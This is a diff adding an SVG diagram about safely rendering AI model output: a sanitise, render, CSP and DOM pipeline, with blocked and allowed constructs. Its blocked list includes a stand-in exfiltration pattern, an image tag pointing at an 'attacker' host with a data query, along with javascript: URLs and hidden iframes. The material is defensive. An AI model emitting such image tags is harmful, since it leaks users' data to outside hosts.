@@ -1,0 +1,91 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 800 480" role="img" aria-labelledby="rpTitle rpDesc">
+  <title id="rpTitle">Text becomes markup becomes code</title>
+  <desc id="rpDesc">Model output passes through sanitization and rendering before it reaches the page. Sanitization strips script and event handlers; rendering resolves images and links. A CSP wall between rendering and the DOM blocks inline script, external fetches, and arbitrary frames. Below, three blocked constructs and three allowed ones are listed.</desc>
+  <defs>
+    <style>
+      text { font-family: ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; fill: #e5e7eb; }
+      .title { font-size: 21px; font-weight: 750; fill: #f8fafc; }
+      .sub { font-size: 13px; fill: #94a3b8; }
+      .stage { font-size: 9.5px; font-weight: 750; fill: #e2e8f0; }
+      .detail { font-size: 8px; fill: #94a3b8; }
+      .wall { font-size: 7.5px; font-weight: 800; letter-spacing: .08em; fill: #a5b4fc; }
+      .bh { font-size: 8.5px; font-weight: 800; letter-spacing: .07em; }
+      .item { font-size: 8.5px; fill: #cbd5e1; }
+      .bandh { font-size: 9.5px; font-weight: 750; letter-spacing: .08em; fill: #a5b4fc; }
+      .band { font-size: 10px; fill: #cbd5e1; }
+      .tiny { font-size: 8.5px; fill: #64748b; }
+    </style>
+    <marker id="rpArrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="5" markerHeight="5" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#64748b"/>
+    </marker>
+  </defs>
+
+  <rect x="0" y="0" width="800" height="480" rx="16" fill="#0b1020" stroke="#1e293b"/>
+  <text x="28" y="40" class="title">Text becomes markup becomes code</text>
+  <text x="28" y="62" class="sub">The model writes text. The renderer decides whether that text gets to act.</text>
+
+  <!-- pipeline -->
+  <rect x="28" y="96" width="140" height="76" rx="8" fill="#101728" stroke="#334155"/>
+  <text x="42" y="120" class="stage">model text</text>
+  <text x="42" y="138" class="detail">markdown, links,</text>
+  <text x="42" y="150" class="detail">images, HTML</text>
+
+  <rect x="188" y="96" width="140" height="76" rx="8" fill="#101728" stroke="#155e75"/>
+  <rect x="188" y="96" width="140" height="3" rx="1.5" fill="#22d3ee"/>
+  <text x="202" y="120" class="stage" style="fill:#67e8f9">sanitize</text>
+  <text x="202" y="138" class="detail">strip script, events,</text>
+  <text x="202" y="150" class="detail">unsafe URLs</text>
+
+  <rect x="348" y="96" width="140" height="76" rx="8" fill="#101728" stroke="#4c1d95"/>
+  <rect x="348" y="96" width="140" height="3" rx="1.5" fill="#a78bfa"/>
+  <text x="362" y="120" class="stage" style="fill:#c4b5fd">render</text>
+  <text x="362" y="138" class="detail">resolve images,</text>
+  <text x="362" y="150" class="detail">link previews</text>
+
+  <!-- wall -->
+  <rect x="506" y="88" width="16" height="92" rx="4" fill="#1e1b4b" stroke="#818cf8"/>
+  <text x="514" y="80" class="wall" text-anchor="middle">CSP</text>
+
+  <rect x="540" y="96" width="140" height="76" rx="8" fill="#101728" stroke="#065f46"/>
+  <rect x="540" y="96" width="140" height="3" rx="1.5" fill="#6ee7b7"/>
+  <text x="554" y="120" class="stage" style="fill:#6ee7b7">DOM</text>
+  <text x="554" y="138" class="detail">text and allowlisted</text>
+  <text x="554" y="150" class="detail">resources only</text>
+
+  <rect x="698" y="96" width="74" height="76" rx="8" fill="#101728" stroke="#334155"/>
+  <text x="710" y="120" class="stage">user</text>
+  <text x="710" y="138" class="detail">reads</text>
+  <text x="710" y="150" class="detail">or clicks</text>
+
+  <line x1="168" y1="134" x2="182" y2="134" stroke="#64748b" marker-end="url(#rpArrow)"/>
+  <line x1="328" y1="134" x2="342" y2="134" stroke="#64748b" marker-end="url(#rpArrow)"/>
+  <line x1="488" y1="134" x2="500" y2="134" stroke="#64748b" marker-end="url(#rpArrow)"/>
+  <line x1="522" y1="134" x2="534" y2="134" stroke="#64748b" marker-end="url(#rpArrow)"/>
+  <line x1="680" y1="134" x2="694" y2="134" stroke="#64748b" marker-end="url(#rpArrow)"/>
+
+  <text x="506" y="198" class="detail" style="fill:#64748b">inline script · external fetch · frames</text>
+
+  <!-- blocked / allowed -->
+  <rect x="28" y="216" width="366" height="140" rx="9" fill="#1a0f16" stroke="#9f1239"/>
+  <text x="44" y="238" class="bh" style="fill:#fda4af">BLOCKED AT THE BOUNDARY</text>
+  <text x="44" y="262" class="item">✕  &lt;script&gt; and on* handlers</text>
+  <text x="44" y="282" class="item">✕  &lt;img src="https://attacker/…?data=…"&gt;</text>
+  <text x="44" y="302" class="item">✕  javascript: and data: URLs</text>
+  <text x="44" y="322" class="item">✕  hidden iframes and forms</text>
+  <text x="44" y="342" class="item">✕  auto-fetching link previews</text>
+
+  <rect x="406" y="216" width="366" height="140" rx="9" fill="#101728" stroke="#065f46"/>
+  <text x="422" y="238" class="bh" style="fill:#6ee7b7">ALLOWED, WITH LIMITS</text>
+  <text x="422" y="262" class="item">✓  plain text and code blocks</text>
+  <text x="422" y="282" class="item">✓  images from the proxy allowlist</text>
+  <text x="422" y="302" class="item">✓  links, with rel and a warning</text>
+  <text x="422" y="322" class="item">✓  attachments served from your origin</text>
+  <text x="422" y="342" class="item">✓  downloads with a filename you set</text>
+
+  <!-- band -->
+  <rect x="28" y="372" width="744" height="52" rx="9" fill="#0f1b2e" stroke="#818cf8"/>
+  <text x="46" y="392" class="bandh">RENDER SAFELY, THEN TRUST NOTHING</text>
+  <text x="46" y="412" class="band">Sanitization handles the payload. CSP and a proxy handle the channel it would use.</text>
+
+  <text x="28" y="452" class="tiny">A markdown image is an HTTP request. Treat it like one.</text>
+</svg>
